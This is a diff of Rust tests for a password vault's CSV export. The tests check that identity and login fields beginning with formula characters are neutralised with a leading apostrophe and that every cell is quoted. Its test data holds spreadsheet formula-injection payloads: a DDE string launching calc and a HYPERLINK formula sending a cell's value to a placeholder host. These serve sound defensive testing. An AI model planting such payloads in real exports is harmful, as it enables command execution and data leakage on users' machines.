@@ -128,18 +128,58 @@ fn a_formula_title_url_and_folder_are_neutralised_while_secrets_stay_raw() {
 }
 
 #[test]
-fn an_identity_that_looks_like_a_formula_is_exported_unchanged() {
-    let full_name = "=cmd|'/c calc'!A1".to_string();
+fn every_identity_field_that_looks_like_a_formula_is_neutralised() {
+    let formula = "=cmd|'/c calc'!A1";
     let mut identity = Identity::default();
-    identity.full_name = full_name.clone();
+    identity.label = formula.into();
+    identity.full_name = formula.into();
+    identity.email = formula.into();
+    identity.phone = "+1 555 0100".into();
+    identity.address_line1 = formula.into();
+    identity.address_line2 = formula.into();
+    identity.city = formula.into();
+    identity.region = formula.into();
+    identity.postal_code = formula.into();
+    identity.country = formula.into();
     let mut payload = VaultPayload::default();
     payload.identities = vec![identity];
     let csv = String::from_utf8(identities_csv_bytes(&payload).expect("export")).expect("utf8");
 
-    assert!(
-        csv.contains(&full_name),
-        "the identity was rewritten:\n{csv}"
+    for column in [
+        "label",
+        "full_name",
+        "email",
+        "address_line1",
+        "address_line2",
+        "city",
+        "region",
+        "postal_code",
+        "country",
+    ] {
+        assert_eq!(cell(&csv, column), format!("'{formula}"), "{column}: {csv}");
+    }
+    assert_eq!(cell(&csv, "phone"), "'+1 555 0100", "{csv}");
+}
+
+#[test]
+fn login_text_fields_that_look_like_formulas_are_neutralised() {
+    let mut entry = VaultEntry::default();
+    entry.username = "=HYPERLINK(\"https://example.test/?\"&E2,\"open\")".into();
+    entry.email = "+cmd|'/c calc'!A1".into();
+    entry.notes = Some("@SUM(1+1)".into());
+    entry.recovery_email = Some("-2+3".into());
+    entry.recovery_phone = Some("\tfictional".into());
+    let csv = export_with(entry);
+
+    assert_eq!(
+        cell(&csv, "username"),
+        "'=HYPERLINK(\"https://example.test/?\"&E2,\"open\")",
+        "{csv}"
     );
+    assert_eq!(cell(&csv, "email"), "'+cmd|'/c calc'!A1", "{csv}");
+    assert_eq!(cell(&csv, "notes"), "'@SUM(1+1)", "{csv}");
+    assert_eq!(cell(&csv, "recovery_email"), "'-2+3", "{csv}");
+    assert_eq!(cell(&csv, "recovery_phone"), "'\tfictional", "{csv}");
 }
 
 #[test]
@@ -213,4 +253,26 @@ fn custom_fields_export_one_per_line_with_a_neutralised_cell() {
         cell(&csv, "custom_fields"),
         "'=Member: fictional-42\nAnswer: fictional-hidden"
     );
+}
+
+#[test]
+fn every_cell_in_both_exports_is_quoted() {
+    let mut entry = VaultEntry::default();
+    entry.title = "Fictional title".into();
+    entry.username = "fictional;=1+1".into();
+    let csv = export_with(entry);
+    let mut identity = Identity::default();
+    identity.full_name = "fictional;=1+1".into();
+    let mut payload = VaultPayload::default();
+    payload.identities = vec![identity];
+    let identities =
+        String::from_utf8(identities_csv_bytes(&payload).expect("export")).expect("utf8");
+
+    for file in [&csv, &identities] {
+        assert!(file.contains("\"fictional;=1+1\""), "{file}");
+        for line in file.lines() {
+            assert!(line.starts_with('"') && line.ends_with('"'), "{line}");
+        }
+    }
+    assert_eq!(cell(&csv, "username"), "fictional;=1+1");
 }
